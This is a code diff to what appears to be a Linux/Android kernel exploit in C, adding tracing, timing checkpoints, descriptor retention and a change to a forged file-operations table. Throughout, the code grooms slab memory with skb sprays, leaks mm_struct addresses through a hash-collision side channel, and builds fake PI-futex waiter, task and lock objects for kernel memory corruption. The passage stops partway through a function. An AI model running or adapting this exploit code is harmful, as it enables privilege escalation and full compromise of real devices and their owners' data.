@@ -118,12 +118,137 @@ void rmg_diag_checkpoint_text(const char *stage, unsigned long long value1,
     fflush(stderr);
   }
 }
+
+void rmg_diag_checkpoint_force(const char *stage,
+                               unsigned long long value1,
+                               unsigned long long value2) {
+  if (rmg_diag_checkpoint_write(0, stage, value1, value2, NULL) != 0) {
+    int saved_errno = errno;
+    fprintf(stderr,
+            "durable checkpoint write failed stage=%s errno=%d\n",
+            stage, saved_errno);
+    fflush(stderr);
+  }
+}
+
+void rmg_diag_checkpoint_text_force(const char *stage,
+                                    unsigned long long value1,
+                                    unsigned long long value2,
+                                    const char *text) {
+  if (rmg_diag_checkpoint_write(0, stage, value1, value2, text) != 0) {
+    int saved_errno = errno;
+    fprintf(stderr,
+            "durable checkpoint write failed stage=%s errno=%d\n",
+            stage, saved_errno);
+    fflush(stderr);
+  }
+}
+#endif
+
+void rmg_diag_thread_affinity_snapshot(const char *role, int route_attempt,
+                                       int requested_cpu, int selected_cpu,
+                                       int pin_errno) {
+#if RMG_DIAG_THREAD_AFFINITY_TRACE
+  int saved_errno = errno;
+  cpu_set_t effective;
+  CPU_ZERO(&effective);
+  errno = 0;
+  int affinity_ret = sched_getaffinity(0, sizeof(effective), &effective);
+  int affinity_errno = affinity_ret == 0 ? 0 : errno;
+  errno = 0;
+  int sched_cpu = sched_getcpu();
+  int cpu_errno = sched_cpu < 0 ? errno : 0;
+  unsigned long long effective_mask = 0;
+  if (affinity_ret == 0) {
+    for (int cpu = 0; cpu < 64 && cpu < CPU_SETSIZE; cpu++) {
+      if (CPU_ISSET(cpu, &effective))
+        effective_mask |= 1ULL << cpu;
+    }
+  }
+  int tid = (int)syscall(SYS_gettid);
+  char snapshot[320];
+  snprintf(snapshot, sizeof(snapshot),
+           "role=%s route=%d tid=%d requested=%d selected=%d pin_errno=%d "
+           "sched_cpu=%d cpu_errno=%d affinity=%d/%d mask=%016llx",
+           role, route_attempt, tid, requested_cpu, selected_cpu, pin_errno,
+           sched_cpu, cpu_errno, affinity_ret, affinity_errno, effective_mask);
+  pr_info("RMG_THREAD_AFFINITY %s\n", snapshot);
+#if defined(RMG_DIAG_DURABLE_LOG) && RMG_DIAG_DURABLE_LOG
+  rmg_diag_checkpoint_text("thread-affinity",
+                           (unsigned long long)(unsigned int)route_attempt,
+                           (unsigned long long)(unsigned int)tid, snapshot);
+#endif
+  errno = saved_errno;
+#else
+  (void)role;
+  (void)route_attempt;
+  (void)requested_cpu;
+  (void)selected_cpu;
+  (void)pin_errno;
+#endif
+}
+
+#if RMG_DIAG_CONTROLLED_MM_TIMING_TRACE
+static uint64_t controlled_mm_timing_now_ns(void) {
+  int saved_errno = errno;
+  struct timespec ts = {0};
+  if (clock_gettime(CLOCK_MONOTONIC, &ts) != 0) {
+    errno = saved_errno;
+    return 0;
+  }
+  errno = saved_errno;
+  return (uint64_t)ts.tv_sec * 1000000000ULL + (uint64_t)ts.tv_nsec;
+}
+
+static uint64_t controlled_mm_timing_lap_us(uint64_t *started_ns) {
+  uint64_t now_ns = controlled_mm_timing_now_ns();
+  uint64_t elapsed_us = *started_ns && now_ns >= *started_ns
+      ? (now_ns - *started_ns) / 1000ULL : 0;
+  *started_ns = now_ns;
+  return elapsed_us;
+}
+
+static uint64_t controlled_mm_timing_elapsed_us(uint64_t started_ns) {
+  uint64_t now_ns = controlled_mm_timing_now_ns();
+  return started_ns && now_ns >= started_ns
+      ? (now_ns - started_ns) / 1000ULL : 0;
+}
+
+static void controlled_mm_timing_checkpoint(
+    int attempt, int pass, int hinted, uint64_t setup_us,
+    uint64_t clone_us, uint64_t memfd_us, uint64_t wait_us,
+    uint64_t child_span_us, uint64_t collision_us, uint64_t hint_match_us,
+    uint64_t brute_force_us, uint64_t cleanup_us, uint64_t total_us,
+    int wait_ok, int collision_ok, int result_fd) {
+  int saved_errno = errno;
+  char text[256];
+  int len = snprintf(
+      text, sizeof(text),
+      "h=%d,s=%llu,c=%llu,m=%llu,w=%llu,span=%llu,x=%llu,hm=%llu,bf=%llu,cl=%llu,t=%llu,wo=%d,co=%d,fd=%d",
+      hinted, (unsigned long long)setup_us,
+      (unsigned long long)clone_us, (unsigned long long)memfd_us,
+      (unsigned long long)wait_us, (unsigned long long)child_span_us,
+      (unsigned long long)collision_us,
+      (unsigned long long)hint_match_us,
+      (unsigned long long)brute_force_us,
+      (unsigned long long)cleanup_us, (unsigned long long)total_us,
+      wait_ok, collision_ok, result_fd);
+  if (len > 0 && (size_t)len < sizeof(text))
+    rmg_diag_checkpoint_text("mmcollect-pass-timing", attempt, pass, text);
+  else
+    rmg_diag_checkpoint_text("mmcollect-pass-timing", attempt, pass,
+                             "format_error");
+  errno = saved_errno;
+}
 #endif
 
 static struct kernelsnitch_shared_state *ks;
 static size_t mm_objs_per_slab;
 static unsigned char *skb_buf;
 static int reclaim_sv[2] = {-1, -1};
+#define CONTROLLED_RECLAIM_RETAINED_FD_MAX 1024
+static int controlled_reclaim_retained_fds[CONTROLLED_RECLAIM_RETAINED_FD_MAX];
+static size_t controlled_reclaim_retained_fd_count;
 static struct mm_ctx prepare_ctx;
 static struct mm_ctx spray_ctx;
 static struct mm_ctx pre_ctx;
@@ -438,6 +563,53 @@ void disable_rseq_for_thread(void) {
 long futex_op(uint32_t *uaddr, int op, uint32_t val,
               const struct timespec *timeout, uint32_t *uaddr2,
               uint32_t val3) {
+#if RMG_DIAG_PI_FUTEX_CALL_TRACE && \
+    defined(RMG_DIAG_DURABLE_LOG) && RMG_DIAG_DURABLE_LOG
+  const unsigned int command = (unsigned int)op & FUTEX_CMD_MASK;
+  const char *command_name = NULL;
+  switch (command) {
+    case FUTEX_LOCK_PI:
+      command_name = "FUTEX_LOCK_PI";
+      break;
+    case FUTEX_UNLOCK_PI:
+      command_name = "FUTEX_UNLOCK_PI";
+      break;
+    case FUTEX_WAIT_REQUEUE_PI:
+      command_name = "FUTEX_WAIT_REQUEUE_PI";
+      break;
+    case FUTEX_CMP_REQUEUE_PI:
+      command_name = "FUTEX_CMP_REQUEUE_PI";
+      break;
+    default:
+      break;
+  }
+  if (command_name != NULL) {
+    const int saved_errno = errno;
+    const unsigned long long tid =
+        (unsigned long long)(unsigned int)syscall(SYS_gettid);
+    const unsigned long long caller_pc =
+        (unsigned long long)(uintptr_t)__builtin_return_address(0);
+    char trace[256];
+    snprintf(trace, sizeof(trace),
+             "op=%s,cmd=%u,flags=%u,uaddr=%p,uaddr2=%p,val=%u,val3=%u,timeout=%p",
+             command_name, command, (unsigned int)op & ~FUTEX_CMD_MASK,
+             (void *)uaddr, (void *)uaddr2, val, val3, (const void *)timeout);
+    rmg_diag_checkpoint_text_force("pi-futex-enter", tid, caller_pc, trace);
+    errno = saved_errno;
+
+    const long result =
+        syscall(SYS_futex, uaddr, op, val, timeout, uaddr2, val3);
+    const int syscall_errno = errno;
+    snprintf(trace, sizeof(trace),
+             "op=%s,cmd=%u,flags=%u,uaddr=%p,uaddr2=%p,val=%u,val3=%u,ret=%ld,errno=%d",
+             command_name, command, (unsigned int)op & ~FUTEX_CMD_MASK,
+             (void *)uaddr, (void *)uaddr2, val, val3, result,
+             syscall_errno);
+    rmg_diag_checkpoint_text_force("pi-futex-exit", tid, caller_pc, trace);
+    errno = syscall_errno;
+    return result;
+  }
+#endif
   return syscall(SYS_futex, uaddr, op, val, timeout, uaddr2, val3);
 }
 
@@ -702,6 +874,7 @@ void put_fake_fops_table(unsigned char *p, size_t off) {
   put64(p, off + FOPS_COMPAT_IOCTL_OFF, text_addr(ASHMEM_COMPAT_IOCTL_CFI));
   put64(p, off + FOPS_MMAP_OFF, text_addr(ASHMEM_MMAP_CFI));
   put64(p, off + FOPS_OPEN_OFF, text_addr(ASHMEM_OPEN_CFI));
+  put64(p, off + FOPS_FLUSH_OFF, 0);
   put64(p, off + FOPS_RELEASE_OFF, text_addr(ASHMEM_RELEASE_CFI));
   put64(p, off + FOPS_SPLICE_READ_OFF, text_addr(COPY_SPLICE_READ_CFI));
   put64(p, off + FOPS_SHOW_FDINFO_OFF, text_addr(ASHMEM_SHOW_FDINFO_CFI));
@@ -847,6 +1020,36 @@ void close_reclaim_sockets(void) {
       reclaim_sv[i] = -1;
     }
   }
+}
+
+static void retain_controlled_reclaim_fd(int fd) {
+  if (fd < 0)
+    return;
+  if (controlled_reclaim_retained_fd_count >=
+      CONTROLLED_RECLAIM_RETAINED_FD_MAX) {
+    pr_warning("controlled reclaim retained-fd registry full; closing fd=%d\n",
+               fd);
+    close(fd);
+    return;
+  }
+  controlled_reclaim_retained_fds[controlled_reclaim_retained_fd_count++] = fd;
+}
+
+static size_t close_controlled_reclaim_retained_fds(void) {
+  size_t count = controlled_reclaim_retained_fd_count;
+  for (size_t i = 0; i < count; i++) {
+    int fd = controlled_reclaim_retained_fds[i];
+    if (fd >= 0)
+      close(fd);
+    controlled_reclaim_retained_fds[i] = -1;
+  }
+  controlled_reclaim_retained_fd_count = 0;
+  pr_info("controlled reclaim released prior-page mm descriptors=%zu\n",
+          count);
+#if defined(RMG_DIAG_DURABLE_LOG) && RMG_DIAG_DURABLE_LOG
+  rmg_diag_checkpoint("reclaim-prior-page-fds-closed", count, 0);
+#endif
+  return count;
 }
 
 int reclaim_receiver_fd(void) {
@@ -1230,8 +1433,28 @@ static int controlled_leak_mm(int cpu_count, uintptr_t hint,
      * the target slab pinned. Keep all four collision constraints even for
      * hinted page-only matching. */
     size_t collisions = KSNITCH_COLLISIONS;
+#if RMG_DIAG_CONTROLLED_MM_TIMING_TRACE
+    const int timing_hinted = current_hint != 0;
+    uint64_t pass_started_ns = 0;
+    uint64_t stage_started_ns = 0;
+    uint64_t setup_us = 0;
+    uint64_t clone_us = 0;
+    uint64_t memfd_us = 0;
+    uint64_t wait_us = 0;
+    uint64_t child_span_us = 0;
+    uint64_t collision_us = 0;
+    uint64_t hint_match_us = 0;
+    uint64_t brute_force_us = 0;
+    uint64_t cleanup_us = 0;
+    int timing_wait_ok = 0;
+    int timing_collision_ok = 0;
+#endif
 #if defined(RMG_DIAG_DURABLE_LOG) && RMG_DIAG_DURABLE_LOG
     rmg_diag_checkpoint("mmcollect-pass-start", scan_attempt, pass);
+#endif
+#if RMG_DIAG_CONTROLLED_MM_TIMING_TRACE
+    pass_started_ns = controlled_mm_timing_now_ns();
+    stage_started_ns = pass_started_ns;
 #endif
 #if RMG_DIAG_CONTROLLED_MM_TRACE_ACTIVE
     uint64_t setup_started = mm_diag_now_ms();
@@ -1247,6 +1470,9 @@ static int controlled_leak_mm(int cpu_count, uintptr_t hint,
     ks->diagnostic_attempt = scan_attempt;
 #endif
     kernelsnitch_set_profile(ks, 512, 64, 8);
+#if RMG_DIAG_CONTROLLED_MM_TIMING_TRACE
+    setup_us = controlled_mm_timing_lap_us(&stage_started_ns);
+#endif
 #if defined(RMG_DIAG_DURABLE_LOG) && RMG_DIAG_DURABLE_LOG
     rmg_diag_checkpoint("mmcollect-setup-done", scan_attempt, pass);
 #endif
@@ -1282,7 +1508,14 @@ static int controlled_leak_mm(int cpu_count, uintptr_t hint,
             scan_attempt, pass, sched_getcpu(), affinity_ok, allowed_count,
             affinity_mask);
 #endif
+#if RMG_DIAG_CONTROLLED_MM_TIMING_TRACE
+    uint64_t child_started_ns = controlled_mm_timing_now_ns();
+    stage_started_ns = child_started_ns;
+#endif
     pid_t child = clone_leak_child();
+#if RMG_DIAG_CONTROLLED_MM_TIMING_TRACE
+    clone_us = controlled_mm_timing_lap_us(&stage_started_ns);
+#endif
 #if defined(RMG_DIAG_DURABLE_LOG) && RMG_DIAG_DURABLE_LOG
     rmg_diag_checkpoint("mmcollect-child-created", child, scan_attempt);
 #endif
@@ -1297,7 +1530,13 @@ static int controlled_leak_mm(int cpu_count, uintptr_t hint,
 #if defined(RMG_DIAG_DURABLE_LOG) && RMG_DIAG_DURABLE_LOG
     rmg_diag_checkpoint("mmcollect-memfd-open", scan_attempt, pass);
 #endif
+#if RMG_DIAG_CONTROLLED_MM_TIMING_TRACE
+    stage_started_ns = controlled_mm_timing_now_ns();
+#endif
     int fd = open_memfd(child);
+#if RMG_DIAG_CONTROLLED_MM_TIMING_TRACE
+    memfd_us = controlled_mm_timing_lap_us(&stage_started_ns);
+#endif
 #if defined(RMG_DIAG_DURABLE_LOG) && RMG_DIAG_DURABLE_LOG
     rmg_diag_checkpoint("mmcollect-memfd-ready", fd, scan_attempt);
 #endif
@@ -1308,6 +1547,9 @@ static int controlled_leak_mm(int cpu_count, uintptr_t hint,
 #endif
     int status = 0;
     pid_t waited;
+#if RMG_DIAG_CONTROLLED_MM_TIMING_TRACE
+    stage_started_ns = controlled_mm_timing_now_ns();
+#endif
 #if RMG_DIAG_CONTROLLED_MM_TRACE_ACTIVE
     uint64_t wait_started = mm_diag_now_ms();
     uint64_t heartbeat_at = 15000;
@@ -1337,6 +1579,10 @@ static int controlled_leak_mm(int cpu_count, uintptr_t hint,
       waited = waitpid(child, &status, 0);
     } while (waited < 0 && errno == EINTR);
 #endif
+#if RMG_DIAG_CONTROLLED_MM_TIMING_TRACE
+    wait_us = controlled_mm_timing_lap_us(&stage_started_ns);
+    child_span_us = controlled_mm_timing_elapsed_us(child_started_ns);
+#endif
 
 #if RMG_DIAG_CONTROLLED_MM_TRACE_ACTIVE
     if (child_timed_out) {
@@ -1365,16 +1611,44 @@ static int controlled_leak_mm(int cpu_count, uintptr_t hint,
 #endif
 #endif
 
+#if RMG_DIAG_CONTROLLED_MM_TIMING_TRACE
+    int wait_ok = waited == child && WIFEXITED(status) &&
+                  WEXITSTATUS(status) == 0;
+    int collision_found = 0;
+    if (wait_ok) {
+      stage_started_ns = controlled_mm_timing_now_ns();
+      collision_found = kernelsnitch_found_collisions(ks);
+      collision_us = controlled_mm_timing_lap_us(&stage_started_ns);
+    }
+    timing_wait_ok = wait_ok;
+    timing_collision_ok = collision_found;
+    if (!wait_ok || !collision_found) {
+#else
     if (waited != child || !WIFEXITED(status) || WEXITSTATUS(status) ||
         !kernelsnitch_found_collisions(ks)) {
+#endif
 #if RMG_DIAG_CONTROLLED_MM_TRACE_ACTIVE
       pr_warning("mmcollect stage=collision-failed attempt=%d pass=%d wait=%d status=%d errno=%d\n",
                  scan_attempt, pass, waited, status, errno);
 #endif
       close(fd);
       ks->state = KERNELSNITCH_MM_NOT_FOUND;
+#if RMG_DIAG_CONTROLLED_MM_TIMING_TRACE
+      stage_started_ns = controlled_mm_timing_now_ns();
+#endif
       kernelsnitch_cleanup(ks);
+#if RMG_DIAG_CONTROLLED_MM_TIMING_TRACE
+      cleanup_us = controlled_mm_timing_lap_us(&stage_started_ns);
+#endif
       ks = NULL;
+#if RMG_DIAG_CONTROLLED_MM_TIMING_TRACE
+      controlled_mm_timing_checkpoint(
+          scan_attempt, pass, timing_hinted, setup_us, clone_us, memfd_us,
+          wait_us, child_span_us, collision_us, hint_match_us, brute_force_us,
+          cleanup_us,
+          controlled_mm_timing_elapsed_us(pass_started_ns), timing_wait_ok,
+          timing_collision_ok, -1);
+#endif
       if (current_hint) {
         current_hint = 0;
         continue;
@@ -1386,7 +1660,13 @@ static int controlled_leak_mm(int cpu_count, uintptr_t hint,
 #if RMG_DIAG_CONTROLLED_MM_TRACE_ACTIVE
       uint64_t match_started = mm_diag_now_ms();
 #endif
+#if RMG_DIAG_CONTROLLED_MM_TIMING_TRACE
+      stage_started_ns = controlled_mm_timing_now_ns();
+#endif
       ks->mm_struct = controlled_match_mm_page(ks, current_hint);
+#if RMG_DIAG_CONTROLLED_MM_TIMING_TRACE
+      hint_match_us = controlled_mm_timing_lap_us(&stage_started_ns);
+#endif
       ks->found = ks->mm_struct != (uintptr_t)-1;
       ks->state = ks->found ? KERNELSNITCH_MM_FOUND
                             : KERNELSNITCH_MM_NOT_FOUND;
@@ -1404,7 +1684,13 @@ static int controlled_leak_mm(int cpu_count, uintptr_t hint,
 #if defined(RMG_DIAG_DURABLE_LOG) && RMG_DIAG_DURABLE_LOG
       rmg_diag_checkpoint("mmcollect-bruteforce-start", scan_attempt, pass);
 #endif
+#if RMG_DIAG_CONTROLLED_MM_TIMING_TRACE
+      stage_started_ns = controlled_mm_timing_now_ns();
+#endif
       kernelsnitch_bruteforce(ks);
+#if RMG_DIAG_CONTROLLED_MM_TIMING_TRACE
+      brute_force_us = controlled_mm_timing_lap_us(&stage_started_ns);
+#endif
 #if defined(RMG_DIAG_DURABLE_LOG) && RMG_DIAG_DURABLE_LOG
       rmg_diag_checkpoint("mmcollect-bruteforce-done", scan_attempt, pass);
 #endif
@@ -1417,10 +1703,24 @@ static int controlled_leak_mm(int cpu_count, uintptr_t hint,
     }
 
     uintptr_t mm = ks->mm_struct;
+#if RMG_DIAG_CONTROLLED_MM_TIMING_TRACE
+    stage_started_ns = controlled_mm_timing_now_ns();
+#endif
     kernelsnitch_cleanup(ks);
+#if RMG_DIAG_CONTROLLED_MM_TIMING_TRACE
+    cleanup_us = controlled_mm_timing_lap_us(&stage_started_ns);
+#endif
     ks = NULL;
 #if RMG_DIAG_CONTROLLED_MM_TRACE_ACTIVE
     mm_diag_active = 0;
+#endif
+#if RMG_DIAG_CONTROLLED_MM_TIMING_TRACE
+    controlled_mm_timing_checkpoint(
+        scan_attempt, pass, timing_hinted, setup_us, clone_us, memfd_us,
+        wait_us, child_span_us, collision_us, hint_match_us, brute_force_us,
+        cleanup_us,
+        controlled_mm_timing_elapsed_us(pass_started_ns), timing_wait_ok,
+        timing_collision_ok, mm != (uintptr_t)-1 ? fd : -1);
 #endif
     if (mm != (uintptr_t)-1) {
       *mm_out = mm;
@@ -1437,7 +1737,9 @@ static int controlled_leak_mm(int cpu_count, uintptr_t hint,
   return -1;
 }
 
+#ifndef CONTROLLED_RECLAIM_SCAN_MAX
 #define CONTROLLED_RECLAIM_SCAN_MAX 192
+#endif
 #define CONTROLLED_RECLAIM_GROUPS 32
 #define CONTROLLED_RECLAIM_TRIGGER_SLABS 24
 
@@ -1642,6 +1944,77 @@ static int controlled_collect_mm_slab(
   for (size_t i = 0; i < opaque_count; i++)
     close(opaque[i]);
 
+#if RMG_DIAG_MM_SCAN_OCCUPANCY_TRACE
+  size_t occupancy_bins[6] = {0};
+  size_t occupied_slots = 0;
+  size_t max_occupied_slots = 0;
+  for (size_t group = 0; group < group_count; group++) {
+    size_t count = counts[group];
+    occupied_slots += count;
+    if (count > max_occupied_slots)
+      max_occupied_slots = count;
+    if (count == 0)
+      occupancy_bins[0]++;
+    else if (count < 8)
+      occupancy_bins[1]++;
+    else if (count < 16)
+      occupancy_bins[2]++;
+    else if (count < 24)
+      occupancy_bins[3]++;
+    else if (count < batch)
+      occupancy_bins[4]++;
+    else
+      occupancy_bins[5]++;
+  }
+  char occupancy_text[192];
+  snprintf(occupancy_text, sizeof(occupancy_text),
+           "slots=%zu,max=%zu,opaque=%zu,b0=%zu,b1_7=%zu,b8_15=%zu,"
+           "b16_23=%zu,b24_partial=%zu,bfull=%zu",
+           occupied_slots, max_occupied_slots, opaque_count,
+           occupancy_bins[0], occupancy_bins[1], occupancy_bins[2],
+           occupancy_bins[3], occupancy_bins[4], occupancy_bins[5]);
+  pr_info("mmcollect scan occupancy groups=%zu slots=%zu max=%zu "
+          "opaque=%zu bins=%zu,%zu,%zu,%zu,%zu,%zu\n",
+          group_count, occupied_slots, max_occupied_slots, opaque_count,
+          occupancy_bins[0], occupancy_bins[1], occupancy_bins[2],
+          occupancy_bins[3], occupancy_bins[4], occupancy_bins[5]);
+#if defined(RMG_DIAG_DURABLE_LOG) && RMG_DIAG_DURABLE_LOG
+  rmg_diag_checkpoint_text("mmcollect-scan-occupancy", group_count,
+                           selected != CONTROLLED_RECLAIM_GROUPS,
+                           occupancy_text);
+#endif
+#if RMG_DIAG_MM_SCAN_GROUP_OCCUPANCY_TRACE
+  char group_occupancy_text[224];
+  size_t group_occupancy_len = 0;
+  int group_occupancy_complete = 1;
+  group_occupancy_text[0] = '\0';
+  for (size_t group = 0; group < group_count; group++) {
+    size_t remaining = sizeof(group_occupancy_text) - group_occupancy_len;
+    int appended = snprintf(group_occupancy_text + group_occupancy_len,
+                            remaining, "%s%zu:%zu", group ? "," : "",
+                            group, counts[group]);
+    if (appended < 0 || (size_t)appended >= remaining) {
+      group_occupancy_complete = 0;
+      break;
+    }
+    group_occupancy_len += (size_t)appended;
+  }
+  if (group_occupancy_complete) {
+    pr_info("mmcollect group occupancy groups=%zu index:slots=%s\n",
+            group_count, group_occupancy_text);
+    rmg_diag_checkpoint_text("mmcollect-group-occupancy", group_count,
+                             selected != CONTROLLED_RECLAIM_GROUPS,
+                             group_occupancy_text);
+  } else {
+    pr_warning("mmcollect group occupancy truncated groups=%zu bytes=%zu\n",
+               group_count, group_occupancy_len);
+    rmg_diag_checkpoint_text("mmcollect-group-occupancy-truncated",
+                             group_count, group_occupancy_len,
+                             group_occupancy_text);
+  }
+#endif
+#endif
+
   free(opaque);
   free(seen);
   free(fds);
@@ -1783,6 +2156,11 @@ int release_controlled_mm_slab_page(
   if (slabs_before_out) {
     struct mm_slabinfo info = {0};
     if (!read_mm_slabinfo(&info)) {
+      for (size_t i = 0; i < trigger_count; i++) {
+        if (triggers[i] >= 0)
+          close(triggers[i]);
+      }
+      close(anchor_fd);
       free(triggers);
       return 0;
     }
@@ -1813,7 +2191,20 @@ int release_controlled_mm_slab_page(
   SYSCHK(close(target_fds[batch - 1]));
   target_fds[batch - 1] = -1;
 
-  free(triggers); /* remaining fds intentionally stay open for this attempt */
+  size_t retained_triggers = 0;
+  for (size_t i = 0; i < trigger_count; i++) {
+    if (triggers[i] < 0)
+      continue;
+    retain_controlled_reclaim_fd(triggers[i]);
+    triggers[i] = -1;
+    retained_triggers++;
+  }
+  retain_controlled_reclaim_fd(anchor_fd);
+#if defined(RMG_DIAG_DURABLE_LOG) && RMG_DIAG_DURABLE_LOG
+  rmg_diag_checkpoint("reclaim-trigger-fds-retained", retained_triggers,
+                      controlled_reclaim_retained_fd_count);
+#endif
+  free(triggers);
   if (anchor_fd_out)
     *anchor_fd_out = anchor_fd;
 #if defined(RMG_DIAG_CONTROLLED_RECLAIM_ONLY) && \
@@ -1837,11 +2228,13 @@ static uintptr_t prepare_controlled_kernel_page(int payload_mode) {
     free(skb_buf);
     skb_buf = NULL;
   }
+  close_controlled_reclaim_retained_fds();
   if (!collect_controlled_mm_slab_page(
           &base, target_fds, &buddy_guard_fd, &buddy_base)) {
     pr_warning("controlled mm group collection failed\n");
     return 0;
   }
+  retain_controlled_reclaim_fd(buddy_guard_fd);
 #if defined(RMG_DIAG_CONTROLLED_RECLAIM_ONLY) && \
     RMG_DIAG_CONTROLLED_RECLAIM_ONLY && \
     defined(RMG_DIAG_DURABLE_LOG) && RMG_DIAG_DURABLE_LOG
@@ -1948,6 +2341,7 @@ static uintptr_t prepare_controlled_kernel_page(int payload_mode) {
   int send_errnos[SKB_RECLAIM_SENDS];
   int send_attempts = 0;
   int short_sends = 0;
+  int full_sends = 0;
   unsigned long long sent_bytes = 0;
 #endif
   for (int i = 0; i < SKB_RECLAIM_SENDS; i++) {
@@ -1962,9 +2356,10 @@ static uintptr_t prepare_controlled_kernel_page(int payload_mode) {
     if (send_ret == 0)
       break;
     sent_bytes += (unsigned long long)send_ret;
-    if (send_ret != (ssize_t)SKB_SEND_SIZE) {
+    if (send_ret == (ssize_t)SKB_SEND_SIZE) {
+      full_sends++;
+    } else {
       short_sends++;
-      break;
     }
 #else
     if (sendmsg(reclaim_sv[0], &msg, MSG_DONTWAIT) <= 0)
@@ -1985,12 +2380,16 @@ static uintptr_t prepare_controlled_kernel_page(int payload_mode) {
           SKB_RECLAIM_SENDS, anchor_fd, slab_before,
           slab_after.num_slabs);
 #if defined(RMG_DIAG_COW_SEND_TRACE) && RMG_DIAG_COW_SEND_TRACE
-  int send_stream_complete = sent == SKB_RECLAIM_SENDS;
-  pr_info("controlled reclaim send summary attempts=%d full=%d short=%d "
-          "bytes=%llu requested=%llu complete=%d\n", send_attempts,
-          sent, short_sends, sent_bytes,
-          (unsigned long long)SKB_RECLAIM_SENDS * SKB_SEND_SIZE,
-          send_stream_complete);
+  unsigned long long requested_bytes =
+      (unsigned long long)SKB_RECLAIM_SENDS * SKB_SEND_SIZE;
+  int send_stream_complete = sent == SKB_RECLAIM_SENDS &&
+                             full_sends == SKB_RECLAIM_SENDS &&
+                             short_sends == 0 &&
+                             sent_bytes == requested_bytes;
+  pr_info("controlled reclaim send summary attempts=%d positive=%d "
+          "full=%d short=%d bytes=%llu requested=%llu complete=%d\n",
+          send_attempts, sent, full_sends, short_sends, sent_bytes,
+          requested_bytes, send_stream_complete);
   for (int i = 0; i < send_attempts; i++) {
     pr_info("controlled reclaim send[%d] ret=%zd errno=%d\n", i,
             send_results[i], send_errnos[i]);
@@ -2017,10 +2416,9 @@ static uintptr_t prepare_controlled_kernel_page(int payload_mode) {
     return 0;
   }
 #if defined(RMG_DIAG_COW_SEND_TRACE) && RMG_DIAG_COW_SEND_TRACE
-  /* A short stream is not a valid skb spray. Continue only when the separate
-   * spectrum route independently captured the target page, so this build can
-   * still measure the COW timing path without trusting partial send data. */
-  return (spectrum > 0 || send_stream_complete) ? base : 0;
+  /* A short stream is not a valid skb spray; fail closed before the readiness
+   * and COW diagnostic path, even if the separate spectrum route succeeded. */
+  return send_stream_complete ? base : 0;
 #else
   return (spectrum || sent) ? base : 0;
 #endif
@@ -2377,6 +2775,322 @@ static struct controlled_uring_hold
     controlled_uring_holds[CONTROLLED_URING_MAX];
 static int controlled_uring_hold_count;
 
+#if defined(RMG_DIAG_URING_FIELD_TRACE) && RMG_DIAG_URING_FIELD_TRACE
+#define CONTROLLED_URING_TRACE_MAX_CHUNKS 512
+#if defined(RMG_DIAG_URING_FIELD_VALUE_TRACE) && \
+    RMG_DIAG_URING_FIELD_VALUE_TRACE
+#define CONTROLLED_URING_TRACE_VALUE_COUNT 15
+#endif
+static uint16_t controlled_uring_ring_baseline
+    [CONTROLLED_URING_MAX][CONTROLLED_URING_TRACE_MAX_CHUNKS];
+static uint16_t controlled_uring_sqes_baseline
+    [CONTROLLED_URING_MAX][CONTROLLED_URING_TRACE_MAX_CHUNKS];
+static int controlled_uring_trace_baseline_valid;
+static int controlled_uring_ring_field_delta_seen;
+
+int controlled_uring_field_trace_has_ring_delta(void) {
+  return controlled_uring_ring_field_delta_seen;
+}
+
+static uint64_t controlled_uring_trace_u64(const unsigned char *chunk,
+                                            size_t off) {
+  uint64_t value = 0;
+  memcpy(&value, chunk + off, sizeof(value));
+  return value;
+}
+
+static uint32_t controlled_uring_trace_u32(const unsigned char *chunk,
+                                            size_t off) {
+  uint32_t value = 0;
+  memcpy(&value, chunk + off, sizeof(value));
+  return value;
+}
+
+static uint16_t controlled_uring_trace_field_mask(
+    const unsigned char *chunk
+#if defined(RMG_DIAG_URING_FIELD_VALUE_TRACE) && \
+    RMG_DIAG_URING_FIELD_VALUE_TRACE
+    , uint64_t values[CONTROLLED_URING_TRACE_VALUE_COUNT]
+#endif
+    ) {
+  const size_t payload_off = (size_t)(-SKB_DATA_DELTA);
+  const size_t lock_off = (size_t)LOCK_OFF - payload_off;
+  const size_t waiter_off = (size_t)W0_OFF - payload_off;
+  const size_t task_off = (size_t)FAKE_TASK_OFF - payload_off;
+  uint16_t mask = 0;
+
+#if defined(RMG_DIAG_URING_FIELD_VALUE_TRACE) && \
+    RMG_DIAG_URING_FIELD_VALUE_TRACE
+  values[0] = controlled_uring_trace_u64(chunk, lock_off + 0x08);
+  values[1] = controlled_uring_trace_u64(chunk, lock_off + 0x10);
+  values[2] = controlled_uring_trace_u64(chunk, lock_off + 0x18);
+  values[3] = controlled_uring_trace_u64(chunk, waiter_off + 0x00);
+  values[4] = controlled_uring_trace_u64(chunk, waiter_off + 0x08);
+  values[5] = controlled_uring_trace_u64(chunk, waiter_off + 0x10);
+  values[6] = controlled_uring_trace_u64(
+      chunk, waiter_off + FAKE_WAITER_PI_TREE_ENTRY_OFF);
+  values[7] = controlled_uring_trace_u64(
+      chunk, waiter_off + FAKE_WAITER_PI_TREE_ENTRY_OFF + 0x08);
+  values[8] = controlled_uring_trace_u64(
+      chunk, waiter_off + FAKE_WAITER_PI_TREE_ENTRY_OFF + 0x10);
+  values[9] = controlled_uring_trace_u64(
+      chunk, waiter_off + FAKE_WAITER_TASK_OFF);
+  values[10] = controlled_uring_trace_u64(
+      chunk, waiter_off + FAKE_WAITER_LOCK_OFF);
+  values[11] = controlled_uring_trace_u32(
+      chunk, waiter_off + FAKE_WAITER_PRIO_OFF);
+  values[12] = controlled_uring_trace_u64(
+      chunk, waiter_off + FAKE_WAITER_DEADLINE_OFF);
+  values[13] = controlled_uring_trace_u64(
+      chunk, task_off + FAKE_TASK_PI_WAITERS_OFF);
+  values[14] = controlled_uring_trace_u64(
+      chunk, task_off + FAKE_TASK_PI_WAITERS_OFF + 0x08);
+
+  if (values[0] != (uint64_t)fake_w0)
+    mask |= 1u << 0;
+  if (values[1] != (uint64_t)fake_w0)
+    mask |= 1u << 1;
+  if (values[2] != ((uint64_t)fake_task | 1ULL))
+    mask |= 1u << 2;
+  if (values[3] != 0)
+    mask |= 1u << 3;
+  if (values[4] != 0)
+    mask |= 1u << 4;
+  if (values[5] != 0)
+    mask |= 1u << 5;
+  if (values[6] != (uint64_t)fake_parent ||
+      values[7] != (uint64_t)fake_right ||
+      values[8] != (uint64_t)fake_left)
+    mask |= 1u << 6;
+  if (values[9] != (uint64_t)fake_task)
+    mask |= 1u << 7;
+  if (values[10] != (uint64_t)fake_lock)
+    mask |= 1u << 8;
+  if (values[11] != FAKE_WAITER_PRIO)
+    mask |= 1u << 9;
+  if (values[12] != 0)
+    mask |= 1u << 10;
